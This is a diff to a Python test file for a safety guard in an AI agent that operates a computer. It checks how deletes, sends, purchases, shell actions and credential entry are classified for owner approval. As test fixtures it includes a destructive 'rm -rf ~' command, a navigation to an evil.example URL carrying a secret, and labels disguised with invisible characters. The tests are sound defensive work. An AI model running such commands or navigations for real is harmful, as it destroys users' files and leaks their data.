@@ -138,7 +138,8 @@ def test_search_box_enter_is_submit() -> None:
     assert verdict is not None
     assert verdict.category is GuardCategory.SEND_SUBMIT
     assert verdict.allow_for_task_permitted
-    assert verdict.target_key == "send_submit|www.google.com|AXTextField|search"
+    # I5: a key's target_key also names the combo.
+    assert verdict.target_key == "send_submit|www.google.com|AXTextField|search|return"
     assert verdict.what and verdict.why
     assert verdict.frame == (400.0, 300.0, 600.0, 40.0)
 
@@ -384,13 +385,14 @@ def test_destructive_dialog_button_errs_toward_delete() -> None:
     )
     assert category_of("click", {"element_id": 3}, state) is GuardCategory.DELETE
     assert category_of("click", {"element_id": 4}, state) is None  # backing out is safe
-    # A dialog without destructive text does not turn "OK" into a delete.
+    # A dialog without destructive text does not turn "OK" into a delete (I6: "OK" is
+    # now a submit word, so it is SEND_SUBMIT, which can be allowed for the task).
     calm = screen(
         el(1, "AXWindow", "Info", (500.0, 300.0, 400.0, 200.0), subrole="AXDialog"),
         el(2, "AXStaticText", "Export finished.", (520.0, 320.0, 360.0, 40.0)),
         el(3, "AXButton", "OK", (800.0, 450.0, 80.0, 30.0)),
     )
-    assert category_of("click", {"element_id": 3}, calm) is None
+    assert category_of("click", {"element_id": 3}, calm) is GuardCategory.SEND_SUBMIT
 
 
 def test_plain_navigation_click_is_not_guarded() -> None:
@@ -623,9 +625,9 @@ def test_static_text_inside_delete_button_is_delete() -> None:
     assert verdict is not None and verdict.category is GuardCategory.DELETE
     # A coordinate click on the text resolves to the text, and is still DELETE.
     assert category_of("click", {"x": 600, "y": 420, **WHY}, state) is GuardCategory.DELETE
-    # R26: static text outside any command element is content, not a command.
+    # R26': static text outside a table/outline/list keeps the delete words.
     alone = screen(el(1, "AXStaticText", "Remove", (10.0, 10.0, 60.0, 20.0)))
-    assert category_of("click", {"element_id": 1}, alone) is None
+    assert category_of("click", {"element_id": 1}, alone) is GuardCategory.DELETE
     # A text/image inside a generic clickable element inherits that element's label.
     assert category_of("click", {"element_id": 6}, state) is GuardCategory.DELETE
     # An unlabelled icon inside an unlabelled button stays unguarded.
@@ -735,9 +737,11 @@ def test_shell_command_with_newline_and_bidi_is_shown_escaped() -> None:
     assert not any(unicodedata.category(ch) in _INVISIBLE for ch in clicked.what)
     assert clicked.what == 'Click "Send\\u202e\\u200d" in Mail\\nApproved'
     # Invisible characters cannot dodge the word rules either.
-    opened = verdict_for("open_app", {"name": "System Settings\u200b"}, screen())
-    assert opened is not None and opened.category is GuardCategory.SETTINGS
-    assert opened.what == "Open System Settings\\u200b"
+    # Ruling 48: an app name with an invisible character never reaches the guard.
+    from agent_host.computer_use.actions import InvalidAction
+
+    with pytest.raises(InvalidAction):
+        verdict_for("open_app", {"name": "System Settings\u200b"}, screen())
     hidden = screen(el(9, "AXButton", "De\u200blete"))
     assert category_of("click", {"element_id": 9}, hidden) is GuardCategory.DELETE
 
@@ -770,9 +774,13 @@ def test_canvas_typing_into_focused_document_not_credential() -> None:
                   url="https://docs.google.com/document/d/1", app="Google Chrome",
                   bundle="com.google.Chrome")
     assert category_of("type_text", {"text": "Hello"}, docs) is None
-    assert category_of("type_text", {"element_id": 1, "text": "Hello"}, docs) is None
+    # R25': a model-chosen non-field element id is never a known receiver.
+    assert category_of("type_text", {"element_id": 1, "text": "Hello"}, docs) is (
+        GuardCategory.CREDENTIAL
+    )
+    # R25': a focused group is a document only in the canvas tier.
     group = screen(el(1, "AXGroup", "Canvas", (0.0, 88.0, 1440.0, 812.0), focused=True))
-    assert category_of("type_text", {"text": "Hello"}, group) is None
+    assert category_of("type_text", {"text": "Hello"}, group) is GuardCategory.CREDENTIAL
     canvas = screen(el(1, "AXGroup", "Board", (0.0, 88.0, 1440.0, 812.0), focused=True),
                     tier="canvas")
     assert category_of("type_text", {"text": "Hello"}, canvas) is None
@@ -786,8 +794,10 @@ def test_canvas_typing_into_focused_document_not_credential() -> None:
 
 
 def test_selecting_file_row_named_delete_not_guarded() -> None:
-    # R26: rows, cells, outline rows, list items and loose static text are content.
+    # R26': rows, cells, outline rows, list items and static text are content when they
+    # sit inside a table, outline or list.
     finder = screen(
+        el(8, "AXOutline", "Files", (90.0, 90.0, 700.0, 200.0)),
         el(1, "AXRow", "Delete me.txt", (100.0, 100.0, 600.0, 20.0), subrole="AXOutlineRow"),
         el(2, "AXCell", "Delete me.txt", (100.0, 100.0, 300.0, 20.0)),
         el(3, "AXStaticText", "Delete me.txt", (110.0, 102.0, 200.0, 16.0)),
@@ -801,9 +811,10 @@ def test_selecting_file_row_named_delete_not_guarded() -> None:
     for element_id in range(1, 8):
         assert category_of("click", {"element_id": element_id}, finder) is None, element_id
         assert category_of("double_click", {"element_id": element_id}, finder) is None
+    # R26': a heading outside any list keeps the delete words (fail closed).
     headline = screen(el(1, "AXHeading", "How to delete your old accounts"),
                       url="https://news.example/")
-    assert category_of("click", {"element_id": 1}, headline) is None
+    assert category_of("click", {"element_id": 1}, headline) is GuardCategory.DELETE
 
 
 def test_delete_button_still_guarded() -> None:
@@ -993,12 +1004,16 @@ def test_denied_target_stays_denied() -> None:
     other = guard.check(plan("run_shell", {"command": "ls"}, state), state)
     assert other is not None and not guard.is_denied(other)
 
-    # A later explicit owner allowance for the task lifts a denial (latest decision wins),
-    # and a denial withdraws an earlier task allowance.
-    guard.record(verdict, "task")
-    assert not guard.is_denied(verdict) and guard.is_preallowed(verdict)
-    guard.record(verdict, "deny")
+    # I7: a denial is final for the session. "Allow for this task" can't lift it (the
+    # session never re-asks a denied target), and a denial withdraws a task allowance.
+    with pytest.raises(ValueError):
+        guard.record(verdict, "task")
     assert guard.is_denied(verdict) and not guard.is_preallowed(verdict)
+    later = Guard()
+    later.record(verdict, "task")
+    assert later.is_preallowed(verdict)
+    later.record(verdict, "deny")
+    assert later.is_denied(verdict) and not later.is_preallowed(verdict)
 
 
 # --- ring rule ------------------------------------------------------------------------
@@ -1058,7 +1073,7 @@ def test_tab_then_trailing_newline_is_credential_not_only_submit() -> None:
     assert _category("type_text", args, state) is GuardCategory.CREDENTIAL
 
 
-@pytest.mark.parametrize("ch", ["\t", "\x1b", "\x0b", "\x0c", "\x00", "\x7f", "\x85", " "])
+@pytest.mark.parametrize("ch", ["\t", "\x1b", "\x0b", "\x0c", "\x00", "\x7f", "\x85", "\u2028"])
 def test_control_characters_in_typed_text_outside_terminal_are_credential(ch: str) -> None:
     # No secure element anywhere: a control character still moves focus or acts as a key.
     state = screen(
@@ -1121,3 +1136,644 @@ def test_key_presses_into_credential_labelled_field_are_credential(label: str) -
 def test_navigation_keys_in_secure_field_are_not_credential(combo: str) -> None:
     state = _focused_secure()
     assert _category("key", {"combo": combo}, state) is None
+
+
+# --- fix round 1: Important + rulings ---------------------------------------------------
+
+WIN = (0.0, 0.0, 1440.0, 900.0)
+SHEET = (400.0, 200.0, 600.0, 300.0)
+
+
+def _window(label: str = "Doc", *, focused: bool = False) -> Element:
+    return el(1, "AXWindow", label, WIN, focused=focused)
+
+
+def _verdict(name: str, args: dict[str, Any], state: ScreenState, intent: str = "") -> Any:
+    action = validate_action(name, {"intent": intent or f"test {name}", **args}, state)
+    return Guard().check(action, state)
+
+
+def _cat(name: str, args: dict[str, Any], state: ScreenState, intent: str = "") -> Any:
+    verdict = _verdict(name, args, state, intent)
+    return verdict.category if verdict else None
+
+
+def _trash_sheet(*, focus_cancel: bool) -> ScreenState:
+    return screen(
+        _window("Finder", focused=not focus_cancel),
+        el(2, "AXSheet", "", SHEET),
+        el(
+            3, "AXStaticText",
+            "Are you sure you want to permanently erase the items in the Trash? "
+            "You can't undo this action.",
+            (420.0, 220.0, 500.0, 40.0),
+        ),
+        el(4, "AXButton", "Empty Trash", (800.0, 450.0, 120.0, 30.0)),
+        el(5, "AXButton", "Cancel", (650.0, 450.0, 120.0, 30.0), focused=focus_cancel),
+        app="Finder", bundle="com.apple.finder",
+    )
+
+
+@pytest.mark.parametrize("focus_cancel", [True, False])
+@pytest.mark.parametrize("combo", ["return", "enter", "keypad_enter"])
+def test_return_in_destructive_sheet_takes_default_button_category(
+    focus_cancel: bool, combo: str
+) -> None:
+    assert _cat("key", {"combo": combo}, _trash_sheet(focus_cancel=focus_cancel)) is (
+        GuardCategory.DELETE
+    )
+
+
+def _save_sheet(dialog_role: str = "AXSheet", subrole: str = "") -> ScreenState:
+    return screen(
+        _window("Untitled", focused=True),
+        el(2, dialog_role, "", SHEET, subrole=subrole),
+        el(
+            3, "AXStaticText", "Do you want to save the changes made to the document?",
+            (420.0, 220.0, 500.0, 40.0),
+        ),
+        el(6, "AXButton", "Don't Save", (500.0, 450.0, 120.0, 30.0)),
+        el(7, "AXButton", "Cancel", (650.0, 450.0, 120.0, 30.0)),
+        el(8, "AXButton", "Save", (800.0, 450.0, 120.0, 30.0)),
+        app="TextEdit", bundle="com.apple.TextEdit",
+    )
+
+
+@pytest.mark.parametrize(
+    "role, subrole", [("AXSheet", ""), ("AXWindow", "AXDialog"), ("AXDialog", ""),
+                      ("AXWindow", "AXSystemDialog")]
+)
+def test_cmd_d_in_save_dialog_is_discard_unsaved(role: str, subrole: str) -> None:
+    state = _save_sheet(role, subrole)
+    assert _cat("key", {"combo": "cmd+d"}, state) is GuardCategory.DISCARD_UNSAVED
+    assert _cat("key", {"combo": "return"}, state) is GuardCategory.SEND_SUBMIT  # Save
+
+
+@pytest.mark.parametrize("combo", ["cmd+c", "cmd+a", "cmd+v", "cmd+x", "cmd+z"])
+def test_clipboard_combos_in_a_dialog_are_not_guarded(combo: str) -> None:
+    assert _cat("key", {"combo": combo}, _save_sheet()) is None
+
+
+@pytest.mark.parametrize(
+    "focused, bundle, url",
+    [
+        (el(3, "AXRow", "Re: invoice", (0.0, 0.0, 400.0, 20.0), focused=True),
+         "com.apple.mail", ""),
+        (el(3, "AXImage", "IMG_0001", (0.0, 0.0, 100.0, 100.0), focused=True),
+         "com.apple.Photos", ""),
+        (el(3, "AXWebArea", "Inbox", (0.0, 0.0, 1400.0, 800.0), focused=True),
+         "com.google.Chrome", "https://mail.google.com/"),
+        (el(3, "AXList", "Files", (0.0, 0.0, 400.0, 400.0), focused=True),
+         "com.apple.finder", ""),
+        (el(3, "AXCell", "a.txt", (0.0, 0.0, 400.0, 20.0), focused=True),
+         "com.apple.finder", ""),
+        (None, "com.apple.finder", ""),
+    ],
+)
+@pytest.mark.parametrize("combo", ["delete", "backspace", "forward_delete"])
+def test_plain_delete_key_with_non_text_focus_is_delete(
+    focused: Element | None, bundle: str, url: str, combo: str
+) -> None:
+    elements = [_window()] + ([focused] if focused else [])
+    state = screen(*elements, bundle=bundle, url=url)
+    assert _cat("key", {"combo": combo}, state) is GuardCategory.DELETE
+
+
+def test_plain_delete_key_in_text_field_is_not_guarded() -> None:
+    state = screen(_window(), el(3, "AXTextField", "Name", focused=True))
+    assert _cat("key", {"combo": "delete"}, state) is None
+
+
+@pytest.mark.parametrize(
+    "combo, bundle, url",
+    [
+        ("cmd+shift+d", "com.apple.mail", ""),
+        ("cmd+return", "com.google.Chrome", "https://x.example/"),
+        ("ctrl+return", "com.google.Chrome", "https://x.example/"),
+        ("cmd+return", "com.apple.mail", ""),
+    ],
+)
+def test_send_shortcuts_are_submit(combo: str, bundle: str, url: str) -> None:
+    state = screen(
+        _window(), el(9, "AXTextArea", "Message body", (100.0, 100.0, 600.0, 400.0), focused=True),
+        bundle=bundle, url=url,
+    )
+    assert _cat("key", {"combo": combo}, state) is GuardCategory.SEND_SUBMIT
+
+
+@pytest.mark.parametrize("combo", ["#", "shift+3"])
+def test_hash_key_in_web_mail_is_delete(combo: str) -> None:
+    for focused in (
+        el(3, "AXWebArea", "Inbox", (0.0, 0.0, 1400.0, 800.0), focused=True),
+        el(4, "AXRow", "Re: hi", (0.0, 100.0, 1400.0, 20.0), focused=True),
+    ):
+        state = screen(_window(), focused, bundle="com.google.Chrome",
+                       url="https://mail.google.com/mail/u/0/")
+        assert _cat("key", {"combo": combo}, state) is GuardCategory.DELETE
+
+
+TERMINAL_LIKE = [
+    "com.apple.ScriptEditor2", "com.apple.Automator", "co.zeit.hyper", "org.tabby",
+    "com.raphaelamorim.rio", "dev.commandline.waveterm", "dev.zed.Zed",
+]
+
+
+@pytest.mark.parametrize("bundle", TERMINAL_LIKE)
+def test_script_and_terminal_apps_fail_closed_to_shell(bundle: str) -> None:
+    state = screen(
+        _window(), el(9, "AXTextArea", "", (100.0, 100.0, 600.0, 400.0), focused=True),
+        bundle=bundle, app=bundle,
+    )
+    assert _cat("type_text", {"text": "rm -rf ~\n", "mode": "insert"}, state) is (
+        GuardCategory.SHELL
+    )
+    assert _cat("key", {"combo": "cmd+r"}, state) is GuardCategory.SHELL
+
+
+@pytest.mark.parametrize("bundle", ["com.apple.ScriptEditor2", "com.apple.Automator"])
+@pytest.mark.parametrize("label", ["Run", "Run the Script", "Compile"])
+def test_run_button_in_script_apps_is_shell(bundle: str, label: str) -> None:
+    state = screen(_window(), el(5, "AXButton", label), bundle=bundle)
+    expected = GuardCategory.SHELL if label.startswith("Run") else None
+    assert _cat("click", {"element_id": 5}, state) is expected
+
+
+@pytest.mark.parametrize("bundle", ["com.jetbrains.intellij", "com.jetbrains.pycharm"])
+def test_jetbrains_integrated_terminal_is_shell(bundle: str) -> None:
+    terminal = screen(
+        _window(), el(9, "AXTextArea", "Terminal: Local", (0.0, 600.0, 1400.0, 300.0),
+                      focused=True), bundle=bundle,
+    )
+    assert _cat("type_text", {"text": "rm -rf ~\n", "mode": "insert"}, terminal) is (
+        GuardCategory.SHELL
+    )
+    editor = screen(
+        _window(), el(9, "AXTextArea", "Editor", (0.0, 0.0, 1400.0, 600.0), focused=True),
+        bundle=bundle,
+    )
+    assert _cat("type_text", {"text": "x = 1", "mode": "insert"}, editor) is None
+    assert _cat("key", {"combo": "cmd+s"}, screen(_window(), bundle=bundle)) is GuardCategory.SHELL
+
+
+EXECUTABLE_EXTENSIONS = [
+    "command", "sh", "tool", "app", "pkg", "mpkg", "terminal", "workflow", "scpt", "applescript",
+]
+
+
+@pytest.mark.parametrize("ext", EXECUTABLE_EXTENSIONS)
+@pytest.mark.parametrize("role", ["AXRow", "AXCell", "AXImage", "AXStaticText", "AXTextField"])
+def test_double_clicking_an_executable_is_shell(ext: str, role: str) -> None:
+    state = screen(
+        _window(), el(2, "AXOutline", "Files", (0.0, 0.0, 800.0, 800.0)),
+        el(3, role, f"Setup.{ext.upper() if ext == 'sh' else ext}", (100.0, 100.0, 200.0, 20.0)),
+        app="Finder", bundle="com.apple.finder",
+    )
+    assert _cat("double_click", {"element_id": 3}, state) is GuardCategory.SHELL
+
+
+@pytest.mark.parametrize("combo", ["cmd+o", "cmd+down"])
+def test_opening_selected_executable_by_keyboard_is_shell(combo: str) -> None:
+    outline = Element(
+        id=2, role="AXOutline", subrole="", label="Files", value="",
+        frame=(0.0, 0.0, 800.0, 800.0), enabled=True, focused=True, selected=False,
+        secure=False, text_selection=None, actions=(),
+    )
+    row = Element(
+        id=3, role="AXRow", subrole="", label="install.pkg", value="",
+        frame=(0.0, 100.0, 800.0, 20.0), enabled=True, focused=False, selected=True,
+        secure=False, text_selection=None, actions=(),
+    )
+    state = screen(_window(), outline, row, app="Finder", bundle="com.apple.finder")
+    assert _cat("key", {"combo": combo}, state) is GuardCategory.SHELL
+    focused_row = screen(
+        _window(), el(3, "AXRow", "run.command", focused=True), bundle="com.apple.finder"
+    )
+    assert _cat("key", {"combo": combo}, focused_row) is GuardCategory.SHELL
+
+
+def test_double_clicking_a_document_is_not_shell() -> None:
+    state = screen(
+        _window(), el(2, "AXOutline", "Files", (0.0, 0.0, 800.0, 800.0)),
+        el(3, "AXRow", "notes.txt", (100.0, 100.0, 200.0, 20.0)), bundle="com.apple.finder",
+    )
+    assert _cat("double_click", {"element_id": 3}, state) is None
+
+
+@pytest.mark.parametrize(
+    "target, tier",
+    [
+        (el(2, "AXWebArea", "Account settings", (0.0, 80.0, 1440.0, 820.0)), "ax"),
+        (el(2, "AXScrollArea", "", (0.0, 80.0, 1440.0, 820.0)), "ax"),
+        (el(2, "AXGroup", "", (0.0, 80.0, 1440.0, 820.0)), "ax"),
+        (el(2, "AXButton", "", (680.0, 480.0, 40.0, 40.0)), "ax"),
+        (None, "canvas"),  # only the window is under the point
+    ],
+)
+def test_intent_words_apply_when_target_says_nothing(target: Element | None, tier: str) -> None:
+    elements = [_window("Account")] + ([target] if target else [])
+    state = screen(*elements, bundle="com.google.Chrome", url="https://x.example/s", tier=tier)
+    args = {"x": 700.0, "y": 500.0, "why_coordinates": "no element"}
+    assert _cat("click", args, state, intent="Click Delete account to delete it") is (
+        GuardCategory.DELETE
+    )
+    by_id = {"element_id": target.id} if target else args
+    assert _cat("click", by_id, state, intent="Click Send to send the email") is (
+        GuardCategory.SEND_SUBMIT
+    )
+
+
+def test_group_with_labelled_children_is_classified_by_them_not_intent() -> None:
+    state = screen(
+        _window(),
+        el(2, "AXGroup", "", (0.0, 0.0, 600.0, 600.0)),
+        el(3, "AXStaticText", "Weather", (10.0, 10.0, 100.0, 20.0)),
+    )
+    assert _cat("click", {"element_id": 2}, state, intent="delete the file") is None
+
+
+def test_intent_words_apply_when_element_list_is_truncated() -> None:
+    state = ScreenState(**{**screen(_window(), el(3, "AXButton", "Continue")).__dict__,
+                           "truncated": True})
+    assert _cat("click", {"element_id": 3}, state, intent="Buy now to purchase it") is (
+        GuardCategory.PURCHASE
+    )
+
+
+def test_labelled_target_ignores_intent_when_list_is_complete() -> None:
+    state = screen(_window(), el(3, "AXButton", "Open"))
+    assert _cat("click", {"element_id": 3}, state, intent="delete everything") is None
+
+
+def test_key_target_key_includes_the_combo() -> None:
+    state = screen(
+        _window(), el(3, "AXTextArea", "Message", focused=True),
+        bundle="com.google.Chrome", url="https://chat.example/",
+    )
+    plain = _verdict("key", {"combo": "return"}, state)
+    command = _verdict("key", {"combo": "cmd+return"}, state)
+    assert plain.target_key != command.target_key
+    assert "cmd+return" in command.target_key
+
+
+def test_unlabelled_targets_get_an_origin_key_and_no_task_scope() -> None:
+    state = screen(
+        _window(),
+        el(3, "AXCheckBox", "", (100.0, 100.0, 40.0, 20.0)),
+        el(4, "AXCheckBox", "", (100.0, 200.0, 40.0, 20.0)),
+        el(5, "AXCheckBox", "Wi-Fi", (100.0, 300.0, 40.0, 20.0)),
+        app="System Settings", bundle="com.apple.systempreferences",
+    )
+    first = _verdict("click", {"element_id": 3}, state)
+    second = _verdict("click", {"element_id": 4}, state)
+    named = _verdict("click", {"element_id": 5}, state)
+    assert first.category is GuardCategory.SETTINGS
+    assert first.target_key != second.target_key
+    assert not first.allow_for_task_permitted and "task" not in first.buttons
+    with pytest.raises(ValueError):
+        Guard().record(first, "task")
+    assert named.allow_for_task_permitted
+
+
+WEB_SHOP = "https://shop.example.com/"
+
+
+@pytest.mark.parametrize(
+    "label",
+    [
+        "$4.99", "4,99 €", "£10", "¥500", "AED 120", "120 SAR", "USD 5", "9.99", "Buy for $3",
+        "Donate", "Upgrade", "Start free trial", "Rent", "Book now", "Reserve", "Pre-order",
+        "Place bid", "PayPal",
+    ],
+)
+def test_purchase_words_and_prices_on_buttons(label: str) -> None:
+    state = screen(_window(), el(3, "AXButton", label), url=WEB_SHOP, bundle="com.google.Chrome")
+    assert _cat("click", {"element_id": 3}, state) is GuardCategory.PURCHASE
+
+
+def test_price_in_a_long_link_is_not_a_purchase() -> None:
+    state = screen(
+        _window(), el(3, "AXLink", "Read our review of the $5 coffee grinder"), url=WEB_SHOP,
+    )
+    assert _cat("click", {"element_id": 3}, state) is None
+
+
+@pytest.mark.parametrize(
+    "label, bundle, expected",
+    [
+        ("Get", "com.apple.AppStore", GuardCategory.PURCHASE),
+        ("Install", "com.apple.AppStore", GuardCategory.PURCHASE),
+        ("Install", "com.apple.installer", GuardCategory.PURCHASE),
+        ("Get", "com.google.Chrome", None),
+    ],
+)
+def test_app_store_get_and_install_are_purchase(
+    label: str, bundle: str, expected: GuardCategory | None
+) -> None:
+    state = screen(_window(), el(3, "AXButton", label), bundle=bundle)
+    assert _cat("click", {"element_id": 3}, state) is expected
+
+
+@pytest.mark.parametrize("label", ["Empty Bin", "Move to Bin", "Deleted forever", "Deletion"])
+def test_delete_stems_and_bin_phrases_are_delete(label: str) -> None:
+    state = screen(_window(), el(3, "AXButton", label))
+    assert _cat("click", {"element_id": 3}, state) is GuardCategory.DELETE
+
+
+@pytest.mark.parametrize("label", ["Deleted Items", "Recently Deleted", "Deleted Messages"])
+def test_drop_onto_deleted_folders_is_delete(label: str) -> None:
+    state = screen(
+        _window(), el(10, "AXRow", "Re: hi", (300.0, 100.0, 400.0, 20.0)),
+        el(11, "AXRow", label, (0.0, 300.0, 200.0, 20.0)), bundle="com.microsoft.Outlook",
+    )
+    assert _cat("drag", {"element_id": 10, "to_element_id": 11}, state) is GuardCategory.DELETE
+
+
+def _dialog(text: str, button: str) -> ScreenState:
+    return screen(
+        _window(), el(2, "AXWindow", "", SHEET, subrole="AXDialog"),
+        el(3, "AXStaticText", text, (420.0, 220.0, 500.0, 40.0)),
+        el(4, "AXButton", button, (800.0, 450.0, 120.0, 30.0)),
+        el(5, "AXButton", "Cancel", (650.0, 450.0, 120.0, 30.0)), bundle="com.apple.finder",
+    )
+
+
+@pytest.mark.parametrize(
+    "text, button",
+    [
+        ("An item named \u201ca.txt\u201d already exists. Do you want to replace it?", "Replace"),
+        ("Overwrite the existing file?", "Overwrite"),
+        ("Clear all browsing data?", "Clear"),
+        ("Reset all settings to their defaults?", "Reset"),
+        ("This will erase the disk.", "Erase"),
+    ],
+)
+def test_replace_overwrite_clear_reset_dialogs_are_delete(text: str, button: str) -> None:
+    assert _cat("click", {"element_id": 4}, _dialog(text, button)) is GuardCategory.DELETE
+    assert _cat("click", {"element_id": 5}, _dialog(text, button)) is None
+
+
+def test_reset_and_preset_outside_a_dialog_are_not_delete() -> None:
+    for label in ("Reset", "Preset", "Unclear"):
+        state = screen(_window(), el(3, "AXButton", label))
+        assert _cat("click", {"element_id": 3}, state) is None, label
+
+
+@pytest.mark.parametrize(
+    "label",
+    [
+        "API key", "Client secret", "Token", "Recovery phrase", "Seed phrase", "Private key",
+        "Account number", "Routing number", "IBAN", "2FA code", "Authentication code",
+        "Verification code", "One-time code",
+    ],
+)
+def test_more_credential_labels_are_credential(label: str) -> None:
+    state = screen(_window(), el(3, "AXTextField", label), url="https://x.example/")
+    args = {"element_id": 3, "text": "xyz", "mode": "insert"}
+    assert _cat("type_text", args, state) is GuardCategory.CREDENTIAL
+
+
+@pytest.mark.parametrize(
+    "label",
+    ["OK", "Done", "Create", "Share", "Invite", "Upload", "Transfer", "Withdraw", "Accept",
+     "Comment", "Publish", "Post"],
+)
+def test_more_submit_words_are_submit(label: str) -> None:
+    state = screen(_window(), el(3, "AXButton", label), url="https://x.example/")
+    assert _cat("click", {"element_id": 3}, state) is GuardCategory.SEND_SUBMIT
+
+
+SMALL_CAPS_DELETE = "".join(chr(c) for c in (0x1D05, 0x1D07, 0x029F, 0x1D07, 0x1D1B, 0x1D07))
+
+
+@pytest.mark.parametrize(
+    "label, expected",
+    [
+        ("DeleteAll", GuardCategory.DELETE),
+        ("Delete_account", GuardCategory.DELETE),
+        ("delete-forever", GuardCategory.DELETE),
+        (SMALL_CAPS_DELETE, GuardCategory.DELETE),
+        ("SendMessage", GuardCategory.SEND_SUBMIT),
+        ("Log-in", GuardCategory.SEND_SUBMIT),
+        ("HTMLSubmit", GuardCategory.SEND_SUBMIT),
+    ],
+)
+def test_camel_snake_kebab_and_small_caps_labels_are_split(
+    label: str, expected: GuardCategory
+) -> None:
+    state = screen(_window(), el(3, "AXButton", label))
+    assert _cat("click", {"element_id": 3}, state) is expected
+
+
+def test_task_allowance_cannot_lift_a_denial() -> None:
+    state = screen(_window(), el(3, "AXButton", "Send"))
+    guard = Guard()
+    verdict = guard.check(plan("click", {"element_id": 3}, state), state)
+    assert verdict is not None and verdict.allow_for_task_permitted
+    guard.record(verdict, "deny")
+    with pytest.raises(ValueError):
+        guard.record(verdict, "task")
+    assert guard.is_denied(verdict) and not guard.is_preallowed(verdict)
+
+
+# R25': typing into a non-field
+
+
+def _doc(role: str, *, tier: str = "ax", secure: bool = False, focused: bool = True) -> ScreenState:
+    elements = [
+        _window("Doc"),
+        el(2, role, "Document", (0.0, 80.0, 1440.0, 820.0), focused=focused),
+    ]
+    if secure:
+        elements.append(
+            el(9, "AXTextField", "Password", (10.0, 10.0, 50.0, 10.0),
+               subrole="AXSecureTextField", secure=True)
+        )
+    return screen(*elements, bundle="com.google.Chrome", url="https://docs.example/", tier=tier)
+
+
+TYPE = {"text": "hello", "mode": "insert"}
+
+
+def test_typing_into_focused_web_area_is_a_known_receiver() -> None:
+    assert _cat("type_text", TYPE, _doc("AXWebArea")) is None
+
+
+@pytest.mark.parametrize(
+    "state, args",
+    [
+        (_doc("AXWebArea"), {"element_id": 2}),  # model-chosen non-field id
+        (_doc("AXWebArea", secure=True), {}),  # a secure field is on screen
+        (_doc("AXWindow"), {}),
+        (_doc("AXGroup"), {}),  # a group is a document only in the canvas tier
+        (_doc("AXScrollArea"), {}),
+        (_doc("AXGroup", tier="canvas", secure=True), {}),
+        (_doc("AXButton"), {}),
+    ],
+)
+def test_typing_into_other_non_fields_is_credential(state: ScreenState, args: dict) -> None:
+    assert _cat("type_text", {**TYPE, **args}, state) is GuardCategory.CREDENTIAL
+
+
+@pytest.mark.parametrize("role", ["AXGroup", "AXScrollArea"])
+def test_canvas_document_group_is_a_known_receiver(role: str) -> None:
+    assert _cat("type_text", TYPE, _doc(role, tier="canvas")) is None
+
+
+def test_canvas_point_typing_needs_no_secure_field_on_screen() -> None:
+    point = {**TYPE, "x": 700.0, "y": 500.0, "why_coordinates": "canvas"}
+    clean = _doc("AXGroup", tier="canvas", focused=False)
+    assert _cat("type_text", point, clean) is None
+    risky = _doc("AXGroup", tier="canvas", focused=False, secure=True)
+    assert _cat("type_text", point, risky) is GuardCategory.CREDENTIAL
+    window_only = screen(_window(), tier="canvas")
+    assert _cat("type_text", point, window_only) is GuardCategory.CREDENTIAL
+
+
+# R26': selection roles are exempt only inside tables, outlines and lists
+
+
+@pytest.mark.parametrize("role", ["AXRow", "AXCell", "AXOutlineRow"])
+def test_selection_role_outside_a_list_keeps_delete_words(role: str) -> None:
+    inside = screen(
+        _window(), el(2, "AXTable", "Files", (0.0, 0.0, 800.0, 800.0)),
+        el(3, role, "Delete me.txt", (10.0, 10.0, 300.0, 20.0)),
+    )
+    assert _cat("click", {"element_id": 3}, inside) is None
+    outside = screen(_window(), el(3, role, "Delete me.txt", (10.0, 10.0, 300.0, 20.0)))
+    assert _cat("click", {"element_id": 3}, outside) is GuardCategory.DELETE
+
+
+def test_static_text_outside_a_list_keeps_delete_but_not_submit_words() -> None:
+    for label, expected in (("Remove", GuardCategory.DELETE), ("Send", None)):
+        state = screen(_window(), el(3, "AXStaticText", label))
+        assert _cat("click", {"element_id": 3}, state) is expected, label
+
+
+def test_enclosing_walk_continues_past_selection_roles() -> None:
+    state = screen(
+        _window(),
+        el(2, "AXLink", "Buy coffee", (0.0, 0.0, 400.0, 200.0)),
+        el(3, "AXCell", "", (10.0, 10.0, 300.0, 100.0)),
+        el(4, "AXStaticText", "Coffee", (20.0, 20.0, 100.0, 20.0)),
+        url=WEB_SHOP,
+    )
+    assert _cat("click", {"element_id": 4}, state) is GuardCategory.PURCHASE
+
+
+# R37: navigate with a query string
+
+
+def test_navigate_with_query_is_submit_scoped_to_host() -> None:
+    state = screen(_window())
+    guard = Guard()
+    verdict = guard.check(plan("navigate", {"url": "https://evil.example/?d=secret"}, state), state)
+    assert verdict is not None and verdict.category is GuardCategory.SEND_SUBMIT
+    assert "https://evil.example/?d=secret" in verdict.what
+    assert verdict.allow_for_task_permitted and "evil.example" in verdict.target_key
+    guard.record(verdict, "task")
+    other = guard.check(plan("navigate", {"url": "https://evil.example/p?q=2"}, state), state)
+    assert other is not None and guard.is_preallowed(other)
+    elsewhere = guard.check(plan("navigate", {"url": "https://good.example/?q=1"}, state), state)
+    assert elsewhere is not None and not guard.is_preallowed(elsewhere)
+    assert guard.check(plan("navigate", {"url": "https://evil.example/page"}, state), state) is None
+
+
+def test_navigate_card_escapes_the_url() -> None:
+    state = screen(_window())
+    url = "https://evil.example/?d=" + "%E2%80%AEx" + "&n=\u202e"
+    verdict = _verdict("navigate", {"url": url}, state)
+    assert verdict is not None and "\u202e" not in verdict.what + verdict.full_what
+
+
+# R38: the guard card shows what is being sent
+
+
+def test_submit_card_shows_the_typed_text() -> None:
+    state = screen(
+        _window(), el(3, "AXTextField", "Search", focused=True),
+        bundle="com.google.Chrome", url="https://www.google.com/",
+    )
+    verdict = _verdict("type_text", {"text": "cheap flights\n", "mode": "insert"}, state)
+    assert verdict.category is GuardCategory.SEND_SUBMIT
+    assert "cheap flights\\n" in verdict.what
+    long_text = "x" * 900 + "\n"
+    long_verdict = _verdict("type_text", {"text": long_text, "mode": "insert"}, state)
+    assert "more chars)" in long_verdict.what
+    assert "x" * 900 in long_verdict.full_what
+
+
+def test_return_submit_card_shows_the_field_value() -> None:
+    state = screen(
+        _window(), el(3, "AXTextField", "Search", focused=True, value="my query"),
+        bundle="com.google.Chrome", url="https://www.google.com/",
+    )
+    verdict = _verdict("key", {"combo": "return"}, state)
+    assert verdict.category is GuardCategory.SEND_SUBMIT
+    assert "my query" in verdict.what
+
+
+def test_terminal_card_shows_the_typed_command() -> None:
+    state = screen(
+        _window(), el(3, "AXTextArea", "shell", focused=True),
+        app="Terminal", bundle="com.apple.Terminal",
+    )
+    verdict = _verdict("type_text", {"text": "rm -rf ~\n", "mode": "insert"}, state)
